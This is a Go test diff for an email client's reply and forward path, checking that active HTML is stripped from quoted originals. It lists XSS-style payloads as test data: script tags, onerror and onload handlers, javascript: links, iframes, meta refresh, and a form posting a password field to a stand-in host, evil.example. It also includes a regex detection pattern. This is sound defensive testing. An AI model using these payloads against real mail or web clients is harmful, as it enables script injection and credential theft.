@@ -9,6 +9,7 @@ import (
 	"encoding/json"
 	"errors"
 	"fmt"
+	"regexp"
 	"strings"
 	"testing"
 	"time"
@@ -222,6 +223,54 @@ func TestHostileOriginalArrivesWithEverythingActiveRemoved(t *testing.T) {
 func TestHostileOracleSeesAnUnsanitizedOriginal(t *testing.T) {
 	if len(leaks("<div>"+hostileOriginal+"</div>")) == 0 {
 		t.Fatal("the oracle cannot see active content")
+	}
+}
+
+// One active construct per message, for the ones hostileOriginal does not hold and
+// the ones whose removal could depend on what stands beside them. Each original goes
+// through the reply and the forward path to the transmitted bytes.
+func TestEachHostileConstructIsRemovedOnItsOwn(t *testing.T) {
+	// active is what must not arrive: a handler, a script URL, an element that loads
+	// or submits, or the host only those constructs name.
+	active := regexp.MustCompile(`(?i)evil\.example|javascript:|data:text/html|pwned|srcdoc|srcset|http-equiv|@import|\son[a-z]+\s*=|<(script|iframe|object|embed|form|input|svg|meta|base)\b`)
+	for _, tc := range []struct{ name, html string }{
+		{"img onerror", `<img src=x onerror="document.title='pwned'">`},
+		{"cid img with handlers", `<img src="cid:hero@example.com" onerror="document.title='pwned'" onload="document.title='pwned'">`},
+		{"cid with no matching part", `<img src="cid:ghost@example.com" onerror="document.title='pwned'">`},
+		{"svg onload", `<svg onload="document.title='pwned'"><circle r=1></circle></svg>`},
+		{"javascript: link", `<a href="javascript:document.title='pwned'" onclick="document.title='pwned'">link</a>`},
+		{"data:text/html link", `<a href="data:text/html,<script>document.title='pwned'</script>">link</a>`},
+		{"iframe", `<iframe src="https://evil.example/frame" onload="document.title='pwned'"></iframe>`},
+		{"iframe srcdoc", `<iframe srcdoc="&lt;script&gt;document.title='pwned'&lt;/script&gt;"></iframe>`},
+		{"script", `<script>document.title='pwned'</script>`},
+		{"form with autofocus input", `<form action="https://evil.example/post"><input name=pw value=secret onfocus="document.title='pwned'" autofocus></form>`},
+		{"object", `<object data="https://evil.example/o" onload="document.title='pwned'"></object>`},
+		{"embed", `<embed src="https://evil.example/e" onload="document.title='pwned'">`},
+		{"meta refresh", `<meta http-equiv="refresh" content="0;url=https://evil.example/r">`},
+		{"base href", `<base href="https://evil.example/"><a href="relative">rel</a>`},
+		{"style import", `<style>@import url(https://evil.example/x.css); p{color:red}</style>`},
+		{"img srcset", `<img src="https://img.example.com/ok.png" srcset="https://evil.example/t2.png 2x">`},
+	} {
+		if !active.MatchString(tc.html) {
+			t.Fatalf("CONTROL FAILED: the check cannot see %s", tc.name)
+		}
+		for _, kind := range []string{quoteKindReply, quoteKindForward} {
+			t.Run(tc.name+"/"+kind, func(t *testing.T) {
+				raw := relatedMessage("<p>BEFORE</p>"+tc.html+"<p>AFTER</p>", "plain")
+				q, err := assembleQuotedBody(raw, kind, nil, "<p>note</p>", "note", nil, 0)
+				if err != nil {
+					t.Fatal(err)
+				}
+				h, _, _ := outgoing(t, q)
+				if m := active.FindString(h); m != "" {
+					t.Errorf("%q reached the outgoing message:\n%s", m, h)
+				}
+				// What stands beside it arrives, so a clean result is not an empty one.
+				if !strings.Contains(h, "BEFORE") || !strings.Contains(h, "AFTER") {
+					t.Errorf("the original lost its own text:\n%s", h)
+				}
+			})
+		}
 	}
 }
 
